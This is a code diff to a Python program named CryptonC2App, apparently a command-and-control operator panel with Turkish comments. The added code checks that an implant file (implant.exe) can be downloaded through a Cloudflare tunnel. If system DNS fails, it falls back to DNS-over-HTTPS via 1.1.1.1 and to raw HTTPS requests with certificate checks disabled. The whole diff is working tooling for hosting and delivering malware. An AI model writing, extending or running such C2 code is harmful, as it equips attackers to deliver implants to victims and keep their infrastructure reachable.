@@ -949,15 +949,48 @@ class CryptonC2App:
                 self.log(f"❌ cloudflare hata: {e}")
         threading.Thread(target=_run, daemon=True).start()
 
+    @staticmethod
+    def _doh_resolve(host):
+        """System DNS calismazsa 1.1.1.1 DoH ile A kaydi bulur (DNS gerekmez)."""
+        req = urllib.request.Request(
+            f"https://1.1.1.1/dns-query?name={host}&type=A",
+            headers={"accept": "application/dns-json",
+                     "User-Agent": "CryptonC2"})
+        with urllib.request.urlopen(req, timeout=10) as r:
+            d = json.loads(r.read().decode())
+        for a in d.get("Answer", []):
+            if a.get("type") == 1:
+                return a.get("data")
+        return None
+
+    @staticmethod
+    def _https_get(ip, host, path):
+        """IP'ye dogrudan baglanip SNI/Host ile HTTPS GET yapar (DNS'siz)."""
+        raw = socket.create_connection((ip, 443), timeout=10)
+        ctx = ssl.create_default_context()
+        ctx.check_hostname = False
+        ctx.verify_mode = ssl.CERT_NONE
+        s = ctx.wrap_socket(raw, server_hostname=host)
+        s.sendall((f"GET {path} HTTP/1.1\r\nHost: {host}\r\n"
+                   f"Connection: close\r\nUser-Agent: CryptonC2\r\n\r\n"
+                   ).encode())
+        data = b""
+        while True:
+            ch = s.recv(65536)
+            if not ch:
+                break
+            data += ch
+        s.close()
+        return data.partition(b"\r\n\r\n")[2]
+
     def _verify_tunnel(self, host):
-        """Tüneli disaridan test eder: https://host/implant.exe indirilebiliyor mu?
-        DNS/tünel oturması gecikebilecegi icin birkaç kez denenir."""
+        """Tüneli disaridan test eder (system DNS + DoH yedegi ile)."""
         import time as _t
         ctx = ssl.create_default_context()
         ctx.check_hostname = False
         ctx.verify_mode = ssl.CERT_NONE
         last_err = None
-        for attempt in range(8):
+        for attempt in range(5):
             _t.sleep(3 if attempt == 0 else 2)
             try:
                 with urllib.request.urlopen(
@@ -973,7 +1006,18 @@ class CryptonC2App:
                 return
             except Exception as e:
                 last_err = e
-                continue
+        # DNS yedegi: DoH ile IP bul, IP'ye SNI'li HTTPS at
+        try:
+            ip = self._doh_resolve(host)
+            if ip:
+                self.log(f"ℹ system DNS basarisiz → DoH ile cozuldu: {ip}")
+                body = self._https_get(ip, host, "/implant.exe")
+                if len(body) > 1000:
+                    self.log(f"✅ TÜNEL DOĞRULANDI (DoH): https://{host}"
+                             f"/implant.exe ({len(body)} bayt)")
+                    return
+        except Exception as e:
+            last_err = e
         self.log(f"⚠ TÜNEL TESTİ BAŞARISIZ: {last_err} — cloudflared "
                  f"penceresini kontrol et; gerekirse butona tekrar bas.")
 
